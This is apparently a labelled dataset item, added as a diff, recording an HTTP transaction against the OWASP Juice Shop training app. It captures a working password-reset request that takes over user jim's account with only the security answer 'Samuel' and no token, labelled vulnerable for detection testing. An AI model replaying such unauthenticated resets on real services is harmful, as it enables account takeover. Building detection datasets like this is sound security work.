@@ -1,0 +1,142 @@
+{
+  "id": "JS-RESET-L001",
+  "family": "password_reset",
+  "label": "vulnerable",
+  "reference": "https://github.com/juice-shop/juice-shop/blob/master/data/static/challenges.yml",
+  "description": "resetPasswordJimChallenge: đổi mật khẩu jim chỉ bằng câu trả lời bảo mật, không có token nào trong request, response 200 trả về bản ghi user.",
+  "transaction": {
+    "request": {
+      "method": "POST",
+      "url": "http://127.0.0.1:3000/rest/user/reset-password",
+      "headers": {
+        "Host": "127.0.0.1:3000",
+        "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+        "Accept-Encoding": "identity",
+        "Accept": "application/json",
+        "Connection": "keep-alive",
+        "Content-Type": "application/json",
+        "Content-Length": "97"
+      },
+      "header_entries": [
+        {
+          "name": "Host",
+          "value": "127.0.0.1:3000"
+        },
+        {
+          "name": "User-Agent",
+          "value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36"
+        },
+        {
+          "name": "Accept-Encoding",
+          "value": "identity"
+        },
+        {
+          "name": "Accept",
+          "value": "application/json"
+        },
+        {
+          "name": "Connection",
+          "value": "keep-alive"
+        },
+        {
+          "name": "Content-Type",
+          "value": "application/json"
+        },
+        {
+          "name": "Content-Length",
+          "value": "97"
+        }
+      ],
+      "body": "{\"email\": \"jim@juice-sh.op\", \"answer\": \"Samuel\", \"new\": \"Password123!\", \"repeat\": \"Password123!\"}",
+      "parameters": {}
+    },
+    "response": {
+      "status_code": 200,
+      "headers": {
+        "Access-Control-Allow-Origin": "*",
+        "X-Content-Type-Options": "nosniff",
+        "X-Frame-Options": "SAMEORIGIN",
+        "Feature-Policy": "payment 'self'",
+        "X-Recruiting": "/#/jobs",
+        "X-RateLimit-Limit": "100",
+        "X-RateLimit-Remaining": "95",
+        "Date": "Sat, 28 Nov 2026 15:02:38 GMT",
+        "X-RateLimit-Reset": "1795878281",
+        "Content-Type": "application/json; charset=utf-8",
+        "ETag": "W/\"154-OVTJnIjfPrZ9fvXL9SnTCHrtKts\"",
+        "Vary": "Accept-Encoding",
+        "Connection": "keep-alive",
+        "Keep-Alive": "timeout=5"
+      },
+      "header_entries": [
+        {
+          "name": "Access-Control-Allow-Origin",
+          "value": "*"
+        },
+        {
+          "name": "X-Content-Type-Options",
+          "value": "nosniff"
+        },
+        {
+          "name": "X-Frame-Options",
+          "value": "SAMEORIGIN"
+        },
+        {
+          "name": "Feature-Policy",
+          "value": "payment 'self'"
+        },
+        {
+          "name": "X-Recruiting",
+          "value": "/#/jobs"
+        },
+        {
+          "name": "X-RateLimit-Limit",
+          "value": "100"
+        },
+        {
+          "name": "X-RateLimit-Remaining",
+          "value": "95"
+        },
+        {
+          "name": "Date",
+          "value": "Sat, 28 Nov 2026 15:02:38 GMT"
+        },
+        {
+          "name": "X-RateLimit-Reset",
+          "value": "1795878281"
+        },
+        {
+          "name": "Content-Type",
+          "value": "application/json; charset=utf-8"
+        },
+        {
+          "name": "ETag",
+          "value": "W/\"154-OVTJnIjfPrZ9fvXL9SnTCHrtKts\""
+        },
+        {
+          "name": "Vary",
+          "value": "Accept-Encoding"
+        },
+        {
+          "name": "Connection",
+          "value": "keep-alive"
+        },
+        {
+          "name": "Keep-Alive",
+          "value": "timeout=5"
+        }
+      ],
+      "body": "{\"user\":{\"id\":2,\"username\":\"\",\"email\":\"jim@juice-sh.op\",\"password\":\"0REDACTED0REDACTED0REDACTED0REDA\",\"role\":\"customer\",\"deluxeToken\":\"\",\"lastLoginIp\":\"\",\"profileImage\":\"assets/public/images/uploads/default.svg\",\"totpSecret\":\"\",\"isActive\":true,\"createdAt\":\"2026-11-28T14:52:16.522Z\",\"updatedAt\":\"2026-11-28T14:59:40.798Z\",\"deletedAt\":null}}",
+      "response_time_ms": null,
+      "time_to_first_byte_ms": null,
+      "request_sent_at": null,
+      "response_time_source": null
+    }
+  },
+  "expected": [
+    "Password reset accepted without a token"
+  ],
+  "dataset": "juice_shop",
+  "captured_at": "2026-11-28T22:02:38.070068+07:00",
+  "collected_by": "Đặng Đức Tài (thu bằng Claude Code)"
+}
